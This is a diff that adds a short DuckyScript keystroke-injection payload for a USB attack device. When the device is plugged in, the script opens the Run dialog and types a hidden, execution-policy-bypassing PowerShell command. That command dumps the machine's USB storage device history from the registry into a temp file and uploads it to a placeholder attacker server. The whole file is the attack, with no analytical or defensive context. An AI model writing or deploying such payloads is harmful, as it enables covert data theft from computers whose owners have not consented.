@@ -1,0 +1,9 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c
+STRING  "$o=$env:TEMP+'\u.txt';$k='HKLM:\SYSTEM\CurrentControlSet\Enum\USBSTOR\*';Get-ItemProperty
+STRING  $k|%{$_.FriendlyName+' | '+$_.Mfg+' | '+$_.ParentIdPrefix}|Out-File $o -Encoding
+STRING  utf8;$w=New-Object Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$o)|Out-Null"
+ENTER
